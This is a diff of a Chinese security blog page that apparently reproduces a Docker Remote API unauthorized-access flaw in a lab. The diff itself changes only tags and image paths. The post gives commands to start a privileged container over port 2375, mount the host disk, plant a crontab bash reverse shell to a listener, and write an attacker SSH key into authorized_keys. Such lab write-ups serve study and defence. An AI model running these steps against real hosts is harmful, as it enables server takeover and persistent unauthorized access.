@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="web安全,框架漏洞,框架漏洞,Docker,未授权访问," />
+    <meta name="keywords" content="漏洞复现,漏洞复现,GetShell," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/web%E5%AE%89%E5%85%A8/">
-            web安全
+          <a href="/categories/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+            漏洞复现
           </a>
       </span>
     
@@ -252,7 +252,7 @@
   <div class="article-content">
     <div class="markdown-body">
       <p>在ip或者url中访问 http:&#x2F;xx.xx.xx.xx:2375&#x2F;version<br>返回结果如图表示存在未授权访问漏洞</p>
-<p><img src="/images/notes/019/image-20221117000705000.png" alt="image-20221117000705000"></p>
+<p><img src="/images/notes/017/image-20221117000705000.png" alt="image-20221117000705000"></p>
 <p>漏洞复现：<br>kali上安装docker</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">sudo apt-get install docker docker-compose</span><br><span class="line">sudo service docker start</span><br></pre></td></tr></table></figure>
 
@@ -262,29 +262,29 @@
 <p>kali 可以使用 远程方式连接docker</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">docker -H tcp://192.168.241.142:2375 ps</span><br><span class="line">查看镜像</span><br><span class="line">docker -H tcp://192.168.241.142:2375 images  </span><br><span class="line">如果没有镜像可以下载通过远程命令下载一个</span><br><span class="line">docker -H tcp://192.168.241.142:2375 pull alpine</span><br><span class="line">下载完之后，启动一个镜像，当操作者执行docker run —privileged时，Docker将允许容器访问宿主机上的所有设备</span><br><span class="line">docker -H tcp://192.168.241.142:2375 run -it --privileged alpine  bin/sh</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/019/image-20221117000705001.jpg" alt="image-20221117000705001"></p>
+<p><img src="/images/notes/017/image-20221117000705001.jpg" alt="image-20221117000705001"></p>
 <p>在容器内部挂载宿主机磁盘进行逃逸</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">查看磁盘分区情况</span><br><span class="line">fdisk -l</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/019/image-20221117000705002.png" alt="image-20221117000705002"></p>
+<p><img src="/images/notes/017/image-20221117000705002.png" alt="image-20221117000705002"></p>
 <p>创建一个目录文件夹用来挂载</p>
-<p><img src="/images/notes/019/image-20221117000705003.png" alt="image-20221117000705003"></p>
+<p><img src="/images/notes/017/image-20221117000705003.png" alt="image-20221117000705003"></p>
 <p>这里宿主机的主分区是sda1,挂载到wxiaoge</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">mount /dev/sda1 /wxiaoge</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/019/image-20221117000705004.jpg" alt="image-20221117000705004"></p>
+<p><img src="/images/notes/017/image-20221117000705004.jpg" alt="image-20221117000705004"></p>
 <p>通过在挂载进来的宿主机分区创建shell 脚本，写入计划任务反弹shell，kali监听就可以了<br>centos计划任务目录：<code>/var/spool/cron/</code><br>ubuntu计划任务目录：<code>/var/spool/cron/crontabs/</code></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">echo &#x27;*/1 * * * * /get.sh&#x27; &gt;&gt; var/spool/cron/crontabs/root</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">反弹脚本内容 ubuntu </span><br><span class="line">#!/bin/bash</span><br><span class="line">#PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin</span><br><span class="line">bash -c &quot;bash -i &gt;&amp; /dev/tcp/192.168.216.128/10000 0&gt;&amp;1&quot;</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/019/image-20221117000705005.png" alt="image-20221117000705005"></p>
+<p><img src="/images/notes/017/image-20221117000705005.png" alt="image-20221117000705005"></p>
 <p>写公钥登录：<br>生成密钥公钥<br>ssh-keygen -t rsa</p>
-<p><img src="/images/notes/019/image-20221117000705006.png" alt="image-20221117000705006"></p>
+<p><img src="/images/notes/017/image-20221117000705006.png" alt="image-20221117000705006"></p>
 <p>将公钥写入用户目录中</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">/test/home/pwn/.ssh # echo &quot;ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQDg7OKgGMrTLwsIeCKq4wCdTWwomfLHkS5TSyX1GhFjG37XSc9TzJuWBWJRzNta54j4FbO5oyLmO5MkvRoAHTJIxVfs0UcCaXSYRe95LGrF5yJWIKqgKMmRrHCjxFR3tPYP4knaEcMhYKRt+2sX351ZehXfaI0S88qy/WbA1BuES</span><br><span class="line">SqUGj+u/lPM6P+KRPtbNnB3xj8zb6S6HdyztSRcJI9HnTt8WQYNWEjxmvY2ggxrETPdxJhYk2zeWyWhmXzqtPk2bh1FHVlN+yr6dJyarScLLNvFXxDKtttdz5IO8Ax0PH/tmo9Eg9vKPvky8y0i3YHT1chcyDdAGJcVEseeU6VwMf8BeBZ8EbMYyQpK8c2nDTGwap1shBLjlf+yxamO6pvM0NzI+z7v8Gct7Uv6156Be6</span><br><span class="line">Q/+4muT3C00/NGLExfxI4tgc0ysboYlX1R4z9nzIRQhjXu/rMVaGhbcSfNVKrolHaTlZ0yNqbPdA3QYyz8ofxpsTpjrwZ4E2PK2axaKas= kali@kali&quot; &gt;authorized_keys</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/019/image-20221117000705007.png" alt="image-20221117000705007"></p>
-<p>使用密钥登录<br>ssh -i id_rsa <a href="mailto:&#112;&#x77;&#110;&#64;&#49;&#57;&#50;&#46;&#49;&#x36;&#56;&#46;&#50;&#x31;&#x36;&#x2e;&#x31;&#x35;&#48;">pwn@192.168.216.150</a></p>
-<p><img src="/images/notes/019/image-20221117000705008.jpg" alt="image-20221117000705008"></p>
+<p><img src="/images/notes/017/image-20221117000705007.png" alt="image-20221117000705007"></p>
+<p>使用密钥登录<br>ssh -i id_rsa <a href="mailto:&#112;&#119;&#x6e;&#x40;&#x31;&#57;&#x32;&#46;&#49;&#x36;&#x38;&#46;&#x32;&#x31;&#x36;&#x2e;&#x31;&#x35;&#x30;">pwn@192.168.216.150</a></p>
+<p><img src="/images/notes/017/image-20221117000705008.jpg" alt="image-20221117000705008"></p>
 
     </div>
   </div>
@@ -325,20 +325,14 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E6%A1%86%E6%9E%B6%E6%BC%8F%E6%B4%9E/">
-              #框架漏洞
+            <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+              #漏洞复现
             </a>
           </span>
           
           <span class="span--tag">
-            <a href="/tags/Docker/">
-              #Docker
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E6%9C%AA%E6%8E%88%E6%9D%83%E8%AE%BF%E9%97%AE/">
-              #未授权访问
+            <a href="/tags/GetShell/">
+              #GetShell
             </a>
           </span>
           
